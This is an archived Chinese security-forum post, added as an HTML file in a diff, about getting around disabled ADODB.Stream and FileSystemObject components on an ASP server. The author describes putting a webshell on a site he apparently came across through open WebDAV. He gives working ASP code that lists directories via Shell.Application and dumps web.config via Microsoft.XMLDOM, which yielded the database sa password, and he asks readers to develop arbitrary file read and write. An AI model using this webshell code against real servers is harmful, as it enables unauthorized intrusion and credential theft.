@@ -1,0 +1,168 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>ASP在stream以及fso组件被清除后的一点突破</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>ASP在stream以及fso组件被清除后的一点突破</h1>
+
+<div class="meta">
+
+作者：godblack
+
+<br>
+
+发布时间：2013-10-17 21:23:30
+
+<br>
+
+浏览：3707
+
+&nbsp;&nbsp;
+
+评论：8
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">ASP在stream以及fso组件被清除后的一点突破</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2013-10-17 21:23:30</span>
+<span class="meta_comments"><a href="articles-24575.html#comments">8</a></span>
+                        <span class="meta_author"><a href="members-profile-4976.html" title="godblack" rel="author" class="article-meta-data"><i class="fa fa-user"></i>godblack</a></span>
+                        <span class="meta_eyes">3707</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+路遇一站，webdav打开着，可以put，可以move，于是很容易拿到了webshell，但是发现菜刀连不上。仔细一看ADODB.Stream组件无法CreateObject，Scripting.FileSystemObject也一样无法CreateObject。<br>
+<br>
+服务器支持aspx，可是无法上传文件，也无法查看目录。<br>
+<br>
+测试了下，发现SHELL.APPLICATION还在，SHELL.APPLICATION是对目录的操作，以及可以执行命令。<br>
+<br>
+于是先遍历目录：<div id="code0"><pre><code class="vb">szcmd = Server.MapPath("/")<br>
+if (szcmd &lt;&gt; "") then <br>
+set shell=server.createobject("shell.application")<br>
+set fod1=shell.namespace(szcmd) <br>
+set foditems=fod1.items <br>
+for each co in foditems <br>
+response.write "&lt;font color=red&gt;" &amp; co.path &amp; "-----" &amp; co.size &amp; "&lt;/font&gt;&lt;br&gt;" <br>
+next <br>
+end if</code></pre></div>然后，发现网站为aspx搭建，貌似是基于sqlserver。<br>
+<br>
+再测试了下，发现MICROSOFT.XMLDOM组件还在，于是可以读文件，不过仅限对xml文件，即web.config啦：<div id="code1"><pre><code class="vb">set xmldoc=server.createobject("microsoft.xmldom")<br>
+xmldoc.load(server.mappath("web.config"))<br>
+getnodes(xmldoc)<br>
+<br>
+sub getnodes(node)<br>
+<br>
+dim i<br>
+response.write("&lt;br&gt;&lt;b&gt;NodeName:&lt;/b&gt;"&amp;node.nodename&amp;"&lt;br&gt;&lt;b&gt;NodeTypeString:&lt;/b&gt;"&amp;node.nodetypestring&amp;"&lt;br&gt;&lt;b&gt;NodeValue:&lt;/b&gt;"&amp;node.nodevalue&amp;"&lt;br&gt;&lt;b&gt;Text:&lt;/b&gt;"&amp;node.text&amp;"&lt;br&gt;&lt;b&gt;node.childnodes.length:&lt;/b&gt;"&amp;node.childnodes.length&amp;"&lt;p&gt;")<br>
+<br>
+if node.childnodes.length&lt;&gt;0 then<br>
+for i=0 to node.childnodes.length-1<br>
+getnodes(node.childnodes(i))<br>
+next<br>
+end if<br>
+end sub </code></pre></div>于是成功读到sa密码……于是，于是没有于是了。<br>
+<br>
+希望大家研究下，当前条件下如何读任意文件，如何写任意文件，一起讨论。</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/49/76_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-4976.html"><span class="gif_csc" style="color: #9400D3; text-shadow: 2px 2px 5px #9400D3; font-weight: 800;">godblack</span></a><span class="posts">494篇文章</span><span class="posts">1209篇回复</span><span class="verify"><img src="/images/certification.png" alt="T00ls认证专家。" title="T00ls认证专家。"></span>
+        <p><span class="vcard author"><span class="fn">一个高尚的人，一个纯粹的人，一个有道德的人，一个脱离了低级趣味的人，一个有益于人民的人。</span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
